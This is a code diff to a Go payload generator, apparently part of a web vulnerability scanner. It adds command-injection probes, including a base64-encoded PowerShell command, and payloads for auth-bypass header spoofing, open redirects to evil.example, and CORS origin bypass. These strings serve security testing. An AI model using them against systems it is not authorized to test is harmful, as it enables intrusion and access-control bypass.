@@ -1,9 +1,10 @@
 package payload
 
 import (
+	"encoding/base64"
 	"fmt"
-	"net/url"
 	"strings"
+	"unicode/utf16"
 )
 
 // AdaptiveSpec describes the observed target context and failure/WAF signature used to
@@ -228,7 +229,13 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 		if strings.Contains(ctx, "win") || strings.Contains(stack, "win") || strings.Contains(stack, "dotnet") {
 			add(`&echo `+nonce, "cmd_amp_echo", "cmd_win")
 			add(`|set /a 1337+7331`, "cmd_arith_probe", "cmd_win")
-			add(`;powershell -Enc `+url.QueryEscape(nonce), "powershell_enc", "cmd_win")
+			psCmd := "Write-Output '" + nonce + "'"
+			u16 := utf16.Encode([]rune(psCmd))
+			rawBytes := make([]byte, 0, len(u16)*2)
+			for _, w := range u16 {
+				rawBytes = append(rawBytes, byte(w), byte(w>>8))
+			}
+			add(`;powershell -Enc `+base64.StdEncoding.EncodeToString(rawBytes), "powershell_enc", "cmd_win")
 		} else {
 			add(`;printf '`+nonce+`'`, "posix_printf", "cmd_posix")
 			add(`$(printf '`+nonce+`')`, "posix_cmdsubst", "cmd_posix")
@@ -309,6 +316,31 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 		add("1%0d%0aX-Artex-CRLF: "+nonce, "crlf_encoded", "header")
 		add("1%0aX-Artex-CRLF: "+nonce, "lf_encoded", "header")
 		add("1%E5%98%8A%E5%98%8DX-Artex-CRLF: "+nonce, "utf8_overlong_crlf", "header")
+	case "auth_bypass", "auth":
+		add("admin", "param_role_tamper", ctx)
+		add(`{"role":"admin","is_admin":true}`, "json_role_escalation", "json")
+		add("/admin;."+nonce, "semicolon_path_bypass", "path")
+		add("X-Original-URL: /admin", "header_original_url_bypass", "header")
+		add("X-Forwarded-For: 127.0.0.1", "header_xff_bypass", "header")
+	case "redirect", "open_redirect":
+		host := strings.TrimSpace(spec.TargetHost)
+		if host == "" {
+			host = "trusted.local"
+		}
+		add("https://evil.example/"+nonce, "external_https_redirect", "url")
+		add("//evil.example/"+nonce, "protocol_relative_redirect", "url")
+		add("https://"+host+"@evil.example/"+nonce, "userinfo_at_redirect", "url")
+		add("https://evil.example\\@"+host+"/"+nonce, "backslash_authority_redirect", "url")
+		add(`/\evil.example/`+nonce, "slash_backslash_redirect", "url")
+	case "cors":
+		host := strings.TrimSpace(spec.TargetHost)
+		if host == "" {
+			host = "example.com"
+		}
+		add("https://evil.example", "arbitrary_origin", "header")
+		add("null", "null_origin", "header")
+		add("https://"+host+".evil.example", "prefix_suffix_origin", "header")
+		add("https://sub"+host, "unanchored_suffix_origin", "header")
 	}
 	return out
 }
